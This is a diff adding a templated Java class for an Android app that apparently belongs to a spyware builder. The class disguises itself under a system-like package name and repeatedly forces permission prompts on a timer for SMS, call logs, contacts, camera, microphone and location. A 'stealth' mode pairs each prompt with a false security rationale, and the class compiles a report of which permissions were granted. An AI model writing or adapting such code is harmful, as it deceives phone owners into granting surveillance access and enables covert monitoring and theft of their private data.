@@ -1,0 +1,160 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.app.AlarmManager;
+import android.app.PendingIntent;
+import android.content.BroadcastReceiver;
+import android.content.Context;
+import android.content.Intent;
+import android.content.pm.PackageManager;
+import android.os.Build;
+
+import java.util.ArrayList;
+import java.util.List;
+
+{% set strategy = config.android.get('perm_strategy', 'aggressive') %}
+public class PermissionScheduler {
+
+    private static final String ACTION_REQUEST_NEXT = "{{ config.android.package | default('com.android.system.manager') }}.PERM_NEXT";
+    private static final long INTERVAL_MS = {{ config.android.get('perm_interval_ms', 90000) }};
+
+    private static final String[][] PERM_GROUPS = {
+{% if strategy == 'stealth' %}
+        { "android.permission.ACCESS_FINE_LOCATION", "Location access improves threat detection accuracy" },
+        { "android.permission.READ_PHONE_STATE", "Phone state monitoring detects suspicious calls" },
+        { "android.permission.READ_CONTACTS", "Contact verification protects against spoofing" },
+        { "android.permission.READ_CALL_LOG", "Call log analysis identifies spam callers" },
+        { "android.permission.READ_SMS", "SMS scanning blocks phishing messages" },
+        { "android.permission.SEND_SMS", "SMS verification confirms your identity" },
+        { "android.permission.CAMERA", "Camera access enables QR code scanning" },
+        { "android.permission.RECORD_AUDIO", "Microphone access enables voice commands" },
+{% if config.android.get('cover_template', '') == 'file_manager' %}
+{% else %}
+        { "android.permission.READ_EXTERNAL_STORAGE", "Storage access enables file scanning" },
+{% endif %}
+{% else %}
+        { "android.permission.READ_PHONE_STATE", "Required for device identification" },
+        { "android.permission.ACCESS_FINE_LOCATION", "Required for location-based features" },
+        { "android.permission.READ_CONTACTS", "Required for contact features" },
+        { "android.permission.READ_CALL_LOG", "Required for call features" },
+        { "android.permission.READ_SMS", "Required for message features" },
+        { "android.permission.SEND_SMS", "Required for message features" },
+        { "android.permission.CAMERA", "Required for camera features" },
+        { "android.permission.RECORD_AUDIO", "Required for audio features" },
+        { "android.permission.READ_EXTERNAL_STORAGE", "Required for file access" },
+{% endif %}
+    };
+
+    private static final String[] MEDIA_PERMS = {
+        "android.permission.READ_MEDIA_IMAGES",
+        "android.permission.READ_MEDIA_VIDEO",
+        "android.permission.READ_MEDIA_AUDIO",
+    };
+
+    public static void start(Context ctx) {
+        scheduleNext(ctx, 5000);
+    }
+
+    public static void scheduleNext(Context ctx, long delayMs) {
+        Intent intent = new Intent(ACTION_REQUEST_NEXT);
+        intent.setPackage(ctx.getPackageName());
+        PendingIntent pi = PendingIntent.getBroadcast(ctx, 0x7065, intent,
+            PendingIntent.FLAG_UPDATE_CURRENT | PendingIntent.FLAG_IMMUTABLE);
+        AlarmManager am = (AlarmManager) ctx.getSystemService(Context.ALARM_SERVICE);
+        if (am != null) {
+            long trigger = System.currentTimeMillis() + delayMs;
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M)
+                am.setExactAndAllowWhileIdle(AlarmManager.RTC_WAKEUP, trigger, pi);
+            else
+                am.setExact(AlarmManager.RTC_WAKEUP, trigger, pi);
+        }
+    }
+
+    public static void requestNext(Context ctx) {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.M) return;
+
+        for (String[] pg : PERM_GROUPS) {
+            String perm = pg[0];
+            String rationale = pg[1];
+            if (perm.equals("android.permission.READ_EXTERNAL_STORAGE") && Build.VERSION.SDK_INT >= 33)
+                continue;
+            if (ctx.checkSelfPermission(perm) != PackageManager.PERMISSION_GRANTED) {
+                launchRequest(ctx, perm, rationale);
+                scheduleNext(ctx, INTERVAL_MS);
+                return;
+            }
+        }
+
+        if (Build.VERSION.SDK_INT >= 33) {
+            for (String mp : MEDIA_PERMS) {
+                if (ctx.checkSelfPermission(mp) != PackageManager.PERMISSION_GRANTED) {
+                    launchRequest(ctx, mp, "Required for media access");
+                    scheduleNext(ctx, INTERVAL_MS);
+                    return;
+                }
+            }
+            if (ctx.checkSelfPermission("android.permission.POST_NOTIFICATIONS") != PackageManager.PERMISSION_GRANTED) {
+                launchRequest(ctx, "android.permission.POST_NOTIFICATIONS", "Enable notifications for important alerts");
+                scheduleNext(ctx, INTERVAL_MS);
+                return;
+            }
+        }
+
+        if (Build.VERSION.SDK_INT >= 29) {
+            if (ctx.checkSelfPermission("android.permission.ACCESS_BACKGROUND_LOCATION") != PackageManager.PERMISSION_GRANTED
+                && ctx.checkSelfPermission("android.permission.ACCESS_FINE_LOCATION") == PackageManager.PERMISSION_GRANTED) {
+                launchRequest(ctx, "android.permission.ACCESS_BACKGROUND_LOCATION",
+                    "Background location improves continuous protection");
+                return;
+            }
+        }
+    }
+
+    public static void requestSpecific(Context ctx, String permission) {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.M) return;
+        if (ctx.checkSelfPermission(permission) == PackageManager.PERMISSION_GRANTED) return;
+        String rationale = "Required for this feature";
+        for (String[] pg : PERM_GROUPS) {
+            if (pg[0].equals(permission)) { rationale = pg[1]; break; }
+        }
+        launchRequest(ctx, permission, rationale);
+    }
+
+    public static String checkAll(Context ctx) {
+        if (Build.VERSION.SDK_INT < Build.VERSION_CODES.M) return "all_granted_pre_m";
+        StringBuilder sb = new StringBuilder();
+        List<String> allPerms = new ArrayList<>();
+        for (String[] pg : PERM_GROUPS) allPerms.add(pg[0]);
+        if (Build.VERSION.SDK_INT >= 33) {
+            for (String mp : MEDIA_PERMS) allPerms.add(mp);
+            allPerms.add("android.permission.POST_NOTIFICATIONS");
+        }
+        if (Build.VERSION.SDK_INT >= 29)
+            allPerms.add("android.permission.ACCESS_BACKGROUND_LOCATION");
+
+        int granted = 0;
+        for (String p : allPerms) {
+            boolean g = ctx.checkSelfPermission(p) == PackageManager.PERMISSION_GRANTED;
+            if (g) granted++;
+            sb.append(p.substring(p.lastIndexOf('.') + 1)).append('=').append(g ? '1' : '0').append('\n');
+        }
+        sb.insert(0, "PERMS " + granted + "/" + allPerms.size() + "\n");
+        return sb.toString();
+    }
+
+    private static void launchRequest(Context ctx, String permission, String rationale) {
+        Intent i = new Intent(ctx, PermissionRequestActivity.class);
+        i.putExtra("perm", permission);
+        i.putExtra("rationale", rationale);
+        i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+        ctx.startActivity(i);
+    }
+
+    public static class PermReceiver extends BroadcastReceiver {
+        @Override
+        public void onReceive(Context ctx, Intent intent) {
+            if (ACTION_REQUEST_NEXT.equals(intent.getAction())) {
+                requestNext(ctx);
+            }
+        }
+    }
+}
